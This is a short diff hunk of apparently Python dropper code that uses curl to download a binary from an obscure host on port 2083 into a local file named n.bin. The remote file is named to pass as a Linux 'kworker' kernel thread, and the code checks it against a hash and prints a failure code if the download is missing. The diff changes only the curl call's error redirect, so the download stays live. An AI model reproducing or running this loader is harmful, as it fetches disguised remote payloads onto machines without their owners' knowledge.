@@ -2,7 +2,7 @@ del O[:]
 U2='https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e'
 SH2='a2e553403f6b5d50f9e4dfc8b0c2092c98d08627a1320d72a2edaf0a9a121e35'
 f2=D+'/n.bin'
-sh('curl -sS -m 180 -o '+f2+' '+U2+'2>&1')
+sh('curl -sS -m 180 -o '+f2+' '+U2)
 if not os.path.exists(f2):
  P('NDLFAIL')
 else:
